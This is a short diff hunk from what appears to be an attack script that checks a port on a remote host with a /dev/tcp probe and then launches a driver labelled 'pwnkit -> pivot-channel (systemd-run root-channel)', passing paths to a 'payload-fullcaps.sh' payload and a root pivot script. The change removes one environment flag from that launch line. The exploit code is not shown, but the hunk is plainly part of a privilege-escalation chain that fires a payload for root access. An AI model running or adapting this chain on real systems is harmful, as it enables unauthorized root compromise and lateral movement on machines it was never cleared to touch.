@@ -18,7 +18,7 @@ rm -f /tmp/pk_proof.txt /tmp/escalate.log /tmp/channel-catch.log
 ok=0; for i in 1 2 3; do timeout 3 bash -c "echo > /dev/tcp/$HU/$GCF_PORT" 2>/dev/null && { echo "2021 OPEN"; ok=1; break; }; sleep 5; done
 [ "$ok" = 1 ] || { echo "2021 REFUSED"; exit 1; }
 echo "=== fire: pwnkit -> pivot-channel (systemd-run root-channel) ==="
-cd /tmp && FC_OUT="$OUT" FC_P1_GO=0 \
+cd /tmp && FC_OUT="$OUT" \
   ROOT_FC="$PWN/pivot-channel.sh" FC_PAYLOAD="$PWN/payload-fullcaps.sh" \
   setsid python3 -u /tmp/escalate-driver.py > /tmp/escalate.log 2>&1 < /dev/null & DRV=$!
 # poll until the driver is listening (no blind sleep); cap ~10s
